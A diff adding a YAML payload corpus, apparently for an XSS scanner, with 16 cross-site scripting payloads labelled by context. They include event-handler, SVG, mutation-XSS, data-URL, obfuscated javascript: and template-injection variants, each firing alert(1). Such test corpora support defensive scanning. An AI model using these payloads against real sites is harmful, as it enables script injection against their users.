@@ -1,0 +1,99 @@
+surface: xss
+version: 1
+entries:
+  - id: xss-modern-input-focus
+    payload: '<input autofocus onfocus=alert(1)>'
+    context: html_text
+    tags: [modern, event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-modern-select-focus
+    payload: '<select autofocus onfocus=alert(1)>'
+    context: html_text
+    tags: [modern, event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-modern-textarea-focus
+    payload: '<textarea autofocus onfocus=alert(1)>'
+    context: html_text
+    tags: [modern, event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-modern-video-source
+    payload: '<video><source onerror=alert(1)>'
+    context: html_text
+    tags: [modern, event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-modern-audio-source
+    payload: '<audio><source onerror=alert(1)>'
+    context: html_text
+    tags: [modern, event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-modern-svg-animate
+    payload: '<svg><animate onbegin=alert(1) attributeName=x dur=1s>'
+    context: html_text
+    tags: [modern, event-handler, svg]
+    risk: read
+    expected: dialog
+  - id: xss-mxss-mathml
+    payload: '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>'
+    context: html_text
+    tags: [mxss, mathml, aggressive]
+    risk: read
+    expected: dialog
+  - id: xss-mxss-noscript-title
+    payload: '<noscript><p title="</noscript><img src=x onerror=alert(1)>">'
+    context: html_text
+    tags: [mxss, noscript, aggressive]
+    risk: read
+    expected: dialog
+  - id: xss-iframe-srcdoc
+    payload: '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">'
+    context: html_text
+    tags: [iframe, srcdoc]
+    risk: read
+    expected: dialog
+  - id: xss-object-data-base64
+    payload: '<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">'
+    context: html_text
+    tags: [object, data-url]
+    risk: read
+    expected: dialog
+  - id: xss-javascript-tab
+    payload: '<a href="java\tscript:alert(1)">x</a>'
+    context: url_attr
+    tags: [javascript-url, obfuscation]
+    risk: read
+    expected: dialog
+  - id: xss-framework-constructor
+    payload: '{{constructor.constructor(''alert(1)'')()}}'
+    context: js_template
+    tags: [framework, template]
+    risk: read
+    expected: dialog
+  - id: xss-framework-eval
+    payload: '{{$eval.constructor(''alert(1)'')()}}'
+    context: js_template
+    tags: [framework, template]
+    risk: read
+    expected: dialog
+  - id: xss-data-html-base64
+    payload: 'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=='
+    context: url_attr
+    tags: [data-url]
+    risk: read
+    expected: dialog
+  - id: xss-attr-pointerover
+    payload: '" onpointerover="alert(1)'
+    context: attr_double
+    tags: [event-handler]
+    risk: read
+    expected: dialog
+  - id: xss-attr-beforetoggle
+    payload: '" onbeforetoggle="alert(1)'
+    context: attr_double
+    tags: [event-handler, modern]
+    risk: read
+    expected: dialog
